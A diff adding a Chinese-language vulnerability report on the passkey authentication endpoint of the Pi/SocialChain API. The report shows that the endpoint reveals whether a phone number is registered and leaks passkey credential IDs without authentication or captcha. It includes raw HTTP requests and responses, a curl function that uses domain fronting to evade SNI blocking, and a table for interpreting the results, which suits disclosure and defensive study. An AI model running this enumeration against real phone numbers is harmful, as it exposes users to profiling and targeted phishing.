@@ -1,0 +1,100 @@
+# SocialChain passkey authenticate：未认证手机号 oracle + 凭据 ID 回显
+
+## 0. 结论
+
+`POST /api/passkey_credentials/authenticate`（base `https://api.minepi.com/api`，等价 `https://socialchain.app/api`）
+完全不需要认证、不需要 captcha，仅凭一个 E.164 手机号就会返回 WebAuthn 认证参数：
+
+- 已注册号 → `200` + `challenge/timeout/extensions/allowCredentials/rpId`
+- 已注册且绑定过 passkey → `allowCredentials` 里直接给出该账号的 `credential id`
+- 未注册号 / 畸形号 / 缺参 → `500 {"error":"An unexpected error occurred. Please try again later."}`
+
+即：这是一个**无验证码的手机号存在性 oracle**，并额外泄露「是否绑 passkey + 凭据 ID」。
+对照：`/users/phone` 高频请求会触发 captcha，本接口始终不受限制。
+
+## 1. 前置条件
+
+- 目标可达；无需 token / Cookie / captcha / 会话。
+- 一条能直连的出口：若 SNI=`api.minepi.com` 被 RST，用域前置
+  `--resolve example.com:443:34.149.10.176` + `Host: api.minepi.com`，并保持 `--noproxy '*'`。
+- 号码必须是 E.164（`+` + 国码 + 号码）；格式不对会落到 500，与「不存在」同分支。
+
+## 2. 复现（三态对照，务必同一轮跑完）
+
+```http
+### A. 已注册、未绑 passkey
+POST /api/passkey_credentials/authenticate HTTP/1.1
+Host: api.minepi.com
+Content-Type: application/json
+
+{"phone_number":"+15005550001"}
+```
+```http
+HTTP/1.1 200 OK
+{"challenge":"cbDncc8VicbR9FFu_DBhns9wc4ErkaCaOArT-bUOLOs","timeout":120000,"extensions":{},"allowCredentials":[],"rpId":"socialchain.app"}
+```
+
+```http
+### B. 已注册、已绑 passkey —— 凭据 ID 在此泄露
+POST /api/passkey_credentials/authenticate HTTP/1.1
+Host: api.minepi.com
+Content-Type: application/json
+
+{"phone_number":"+15005550002"}
+```
+```http
+HTTP/1.1 200 OK
+{"challenge":"A_wvEc61Evy6-Uo4MDDIvjtyvFpdxbThBEFJNppoOJw","timeout":120000,"extensions":{},
+ "allowCredentials":[{"type":"public-key","id":"g799vAIqA7RWjz4cl32uhbR19MrOXfb8cMJdL8tqmBo"}],
+ "rpId":"socialchain.app"}
+```
+
+```http
+### C. 未注册 / 畸形（阴性对照）
+POST /api/passkey_credentials/authenticate HTTP/1.1
+Host: api.minepi.com
+Content-Type: application/json
+
+{"phone_number":"+15005550077"}
+```
+```http
+HTTP/1.1 500 Internal Server Error
+{"error":"An unexpected error occurred. Please try again later."}
+```
+
+curl 版（域前置写法）：
+```bash
+LB=34.149.10.176
+f(){ curl -sS --noproxy '*' --resolve example.com:443:$LB \
+      -H 'Host: api.minepi.com' -H 'Content-Type: application/json' \
+      -d "{\"phone_number\":\"$1\"}" https://example.com/api/passkey_credentials/authenticate -w '\n%{http_code}\n'; }
+f '+15005550001'   # 200 + allowCredentials:[]
+f '+15005550002'   # 200 + allowCredentials:[{...,"id":"g799..."}]
+f '+15005550077'   # 500
+```
+
+## 3. 判据表
+
+| 输入 | 状态 | 判读 |
+|---|---|---|
+| 已注册、未绑 passkey | 200，`allowCredentials: []` | 号已注册 |
+| 已注册、已绑 passkey | 200，`allowCredentials:[{type,id}]` | 号已注册 + 泄露凭据 ID |
+| 未注册号 | 500 通用错误 | 号不存在 |
+| 畸形（`abc`）/ 缺参 `{}` | 500 通用错误 | 与「不存在」不可区分 |
+
+补充对照：`/users/phone` 对已注册号返回 `200 {"id":2342990525,...}`（还回显自增账号 id），
+但高频会触发 captcha；本接口无此限制。
+
+## 4. 影响
+
+- 批量判定「某手机号是否注册 Pi/SocialChain 账号」，且不受验证码限制。
+- 对已绑 passkey 的账号获取 `credential id`，为后续钓鱼页/伪造认证器/定向攻击提供目标标识。
+- 本身不构成账号接管：`challenge` 每次随机且无状态，凭据 ID 是公开标识而非秘密。
+
+## 5. 失败常见原因
+
+- **号码不带 `+` 或国码** → 落到 500 分支，误判为「不存在」。先用已知已注册自建号定型。
+- **走公司/本地 HTTP 代理** → 回包被改或 Host 分流，出现假 500；先 `--noproxy '*'` 复核。
+- **SNI 被 RST** → 不是接口不存在，换域前置 `--resolve` + `Host` 头。
+- **把 500 当「接口坏了」** → 500 正是阴性分支，必须与 200 成对出现才算 oracle 成立。
+- **合规**：只对自建/预留号段（如 +1 500 555 01xx）做对照，不要枚举真实用户号码。
